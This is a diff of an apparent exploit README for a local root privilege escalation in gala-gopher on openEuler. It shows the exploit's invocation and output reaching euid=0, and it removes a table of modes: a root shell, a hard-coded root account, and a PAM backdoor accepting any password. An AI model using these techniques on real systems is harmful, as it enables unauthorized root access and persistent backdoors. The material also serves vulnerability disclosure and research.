@@ -15,7 +15,7 @@ its observability stack. one command from any unprivileged account, no
 passwords, no setup:
 
 ```
-$ ./afflicted.sh
+$ ./exploit
 [*] checking target
 [+] api up, probe armed, bait: JvmProbeAgent1_0.jar, JvmProbeAgent.jar
 [*] /etc/pam.d/system-auth
@@ -32,14 +32,6 @@ uid=1000(pentest) gid=1000(pentest) euid=0(root)
 
 tested against gala-gopher 2.0.1 on openEuler 24.03 LTS, default install,
 kernel symlink protections on.
-
-## modes
-
-| command | result |
-|---|---|
-| `./afflicted.sh` | interactive root shell |
-| `./afflicted.sh pwn` | root account `sick` / `meow` in passwd and shadow |
-| `./afflicted.sh backdoor` | any user, any password, system wide |
 
 ## the target
 
